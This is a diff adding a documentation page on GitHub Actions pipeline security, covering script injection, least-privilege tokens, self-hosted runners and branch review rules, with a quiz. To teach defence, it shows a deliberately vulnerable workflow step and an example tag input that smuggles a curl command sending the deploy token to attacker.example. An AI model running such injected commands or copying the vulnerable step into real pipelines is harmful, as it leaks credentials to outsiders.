@@ -1,0 +1,221 @@
+---
+title: Pipeline security
+description: Why a pipeline is a target, how a workflow input can run as code, and the token, runner and review rules that limit the damage.
+sidebar:
+  order: 9
+interchange: [security]
+---
+
+import FrontendTerms from '@components/FrontendTerms.astro';
+import Term from '@components/Term.astro';
+import Terms from '@components/Terms.astro';
+import Flow from '@components/Flow.astro';
+import Quiz from '@components/Quiz.tsx';
+
+A pipeline holds the keys to everything it ships to: registry tokens, cloud credentials, sometimes a way into production. Anyone who can make the pipeline run their commands gets those keys. You meet pipeline security when a review flags a `${{ }}` expression inside a `run:` step, or when a branch rule stops you from merging your own pull request.
+
+<FrontendTerms to="XSS">
+  Cross-site scripting happens when text from a user is placed into HTML without escaping, and the browser runs it as code. Script injection in a pipeline is the same mistake with a shell instead of a browser. Text from outside lands inside a command, and the shell runs it.
+
+  **Where it stops being true.** XSS runs in one visitor's browser with that visitor's cookies. Script injection runs on your runner with your pipeline's secrets and tokens.
+</FrontendTerms>
+
+## How it works
+
+### Script injection
+
+Before a `run:` step starts, GitHub replaces every `${{ }}` expression with its value and writes the result into a shell script. Only then does the shell read the script. If the value came from outside, such as a `workflow_dispatch` input, a pull request title or a branch name, the shell cannot tell your code from that text. This is <Term id="script-injection">script injection</Term>, a form of <Term id="injection">injection</Term>.
+
+<Flow
+  title="How a pull request title becomes a command"
+  caption="The expression is pasted into the script before the shell runs, so text in the title runs with the job's secrets."
+  nodes={[
+    { id: 'attacker', label: 'Anyone', detail: 'opens a pull request' },
+    { id: 'expr', label: 'Workflow expression', detail: 'pastes the title into the script' },
+    { id: 'shell', label: 'Shell on the runner', detail: 'runs the script, secrets loaded', highlight: true },
+    { id: 'out', label: 'attacker.example', detail: 'receives the stolen token' },
+  ]}
+  edges={[
+    { from: 'attacker', to: 'expr', label: 'title' },
+    { from: 'expr', to: 'shell', label: 'script text' },
+    { from: 'shell', to: 'out', label: 'curl' },
+  ]}
+/>
+
+Here is a manual deploy workflow that takes a tag as input. The vulnerable step and the fixed step are next to each other.
+
+```yaml title="Vulnerable: the input is pasted into the command"
+on:
+  workflow_dispatch:
+    inputs:
+      tag:
+        description: Release tag to deploy
+        required: true
+
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v7
+      - run: ./scripts/deploy.sh ${{ inputs.tag }}
+        env:
+          DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}
+```
+
+```yaml title="Fixed: the input arrives as a variable and is checked"
+      - uses: actions/checkout@v7
+      - run: |
+          if [[ ! "$TAG" =~ ^v[0-9]+\.[0-9]+\.[0-9]+$ ]]; then
+            echo "tag must look like v1.2.3" >&2
+            exit 1
+          fi
+          ./scripts/deploy.sh "$TAG"
+        env:
+          TAG: ${{ inputs.tag }}
+          DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}
+```
+
+Type `v1.4.0; curl -d "$DEPLOY_TOKEN" https://attacker.example` as the tag. The vulnerable step's script becomes two commands, and the second one sends the token away. In the fixed step the expression only sets the `TAG` variable. The shell reads `"$TAG"` as one quoted value and never parses it as code. The format check then rejects anything that is not a version, so even a harmless-looking odd value never reaches `deploy.sh`.
+
+Apply the same rule to every value from the `github` context that an outsider can set. GitHub names titles, bodies, branch names, commit messages and email addresses as untrusted.
+
+### Token permissions
+
+The <Term id="github-token">GITHUB_TOKEN</Term> is the first thing a stolen job reaches for. Set the workflow default to read-only and raise one permission on the one job that needs it. Once a `permissions` block names any scope, every scope it leaves out is `none`.
+
+```yaml title="Least privilege for the token"
+permissions:
+  contents: read
+
+jobs:
+  image:
+    permissions:
+      contents: read
+      packages: write
+```
+
+Keep the same <Term id="least-privilege">least privilege</Term> for stored secrets. A deploy secret belongs to a protected environment, so only the deploy job can read it.
+
+### Runner risks
+
+A [self-hosted runner](/delivery/github-actions/) sits inside your network and keeps its disk between jobs. A job that runs an attacker's code there can read files left by earlier jobs and reach internal systems. GitHub warns that self-hosted runners should almost never serve public repositories, where anyone can open a pull request.
+
+Third-party actions run on your runner too. A tag such as `@v4` can be moved to new code by whoever controls that repository. Pin actions you do not own to a full commit SHA, so the code cannot change under you.
+
+### Branch rules and reviews
+
+<Term id="branch-protection">Branch protection</Term> rules, or the newer rulesets, guard `main` and the branches that deploy. The rules that matter most:
+
+- Changes arrive only through a pull request, with at least one approval.
+- Required status checks, such as tests, pass before merge.
+- Approvals are dismissed when new commits change the diff.
+- "Require approval of the most recent reviewable push" is on, so someone other than the last person to push must approve.
+
+That last rule closes a gap. Without it, an author can get an approval, push one more commit, and merge code nobody reviewed. Or a reviewer can push a fix to someone else's branch and then approve that same fix. A <Term id="required-review">required review</Term> only means something if the reviewer did not write the last change.
+
+Deployments have a matching setting. A protected environment can require a reviewer and turn on "prevent self-review", so the person who started a deploy cannot approve it.
+
+## See it yourself
+
+Read the review rules on a branch through the API.
+
+```sh frame="terminal" title="Show review rules for main"
+gh api repos/example-org/shop-web/branches/main/protection \
+  --jq '.required_pull_request_reviews | {required_approving_review_count, dismiss_stale_reviews, require_last_push_approval}'
+```
+
+```json
+{
+  "required_approving_review_count": 1,
+  "dismiss_stale_reviews": true,
+  "require_last_push_approval": true
+}
+```
+
+`require_last_push_approval: true` is the rule that stops the last pusher from approving their own change.
+
+To find risky steps, search your workflows for expressions that read outside text inside a `run:` block.
+
+```sh frame="terminal" title="Find untrusted values pasted into scripts"
+grep -rnE '\$\{\{ *(inputs\.|github\.event\.|github\.head_ref)' .github/workflows/
+```
+
+```text
+.github/workflows/deploy.yml:14:      - run: ./scripts/deploy.sh ${{ inputs.tag }}
+.github/workflows/labels.yml:22:          echo "Title: ${{ github.event.pull_request.title }}"
+```
+
+Both lines paste outside text into a shell. Move each value into `env:` and quote the variable.
+
+## When it breaks
+
+| What you see | What it usually means | What to check first |
+|---|---|---|
+| A workflow run made calls to an unknown host | A step ran injected commands or a compromised action | The run's inputs and the title and branch name that started it, then the actions it used |
+| `Resource not accessible by integration` after you tightened permissions | A step needs a scope you removed | Add that one scope to that one job |
+| You cannot merge after approval because of a new commit | The approval was dismissed, or the last push needs someone else's approval | Ask a reviewer who did not push the last commit |
+| A deploy waits for approval and you cannot approve it | The environment prevents self-review | Ask another required reviewer |
+
+## Words to know
+
+<Terms ids={['script-injection', 'injection', 'github-token', 'least-privilege', 'branch-protection', 'required-review']} />
+
+<Quiz
+  client:visible
+  questions={[
+    {
+      id: 'why-env-works',
+      question: 'Why does moving `${{ inputs.tag }}` into `env:` stop the injection?',
+      options: [
+        'Environment variables are encrypted',
+        'The value is no longer pasted into the script text, so the shell treats it as data',
+        'GitHub strips semicolons from env values',
+        'env values cannot be longer than 20 characters',
+      ],
+      answer: 1,
+      explanation: 'The expression only fills a variable. Quoted as `"$TAG"`, the shell passes it as one argument and never runs it.',
+    },
+    {
+      id: 'last-push',
+      question: "A reviewer approves a pull request. The author pushes one more commit and merges. Which rule would have stopped this?",
+      options: [
+        'Required status checks',
+        'Require approval of the most recent reviewable push',
+        'A `permissions` block',
+        'Signed commits',
+      ],
+      answer: 1,
+      explanation: 'That rule needs someone other than the last pusher to approve the latest push. Dismissing stale approvals would also catch it.',
+    },
+    {
+      id: 'packages-write',
+      question: 'A workflow sets `contents: read` at the top. One job pushes images. Where should `packages: write` go?',
+      options: [
+        'At the top, so every job has it',
+        'On the image job only',
+        'In a secret',
+        'Nowhere, the default is enough',
+      ],
+      answer: 1,
+      explanation: 'Raise a permission only where it is used. Every other job keeps a token that can only read.',
+    },
+    {
+      id: 'public-runner',
+      question: 'Why should a public repository avoid self-hosted runners?',
+      options: [
+        'They are slower',
+        'Anyone can open a pull request whose code runs on a machine inside your network that keeps files between jobs',
+        'They cannot read secrets',
+        'GitHub charges extra',
+      ],
+      answer: 1,
+      explanation: 'Hosted runners are thrown away after each job. A self-hosted one keeps state and sits next to your internal systems.',
+    },
+  ]}
+/>
+
+## Go deeper
+
+- [Script injections, GitHub Docs](https://docs.github.com/en/actions/concepts/security/script-injections) shows the attack on a pull request title and lists untrusted contexts.
+- [Secure use reference, GitHub Docs](https://docs.github.com/en/actions/reference/security/secure-use) covers token permissions, pinning actions and self-hosted runners.
+- [About protected branches, GitHub Docs](https://docs.github.com/en/repositories/configuring-branches-and-merges-in-your-repository/managing-protected-branches/about-protected-branches) explains every review and status check rule.
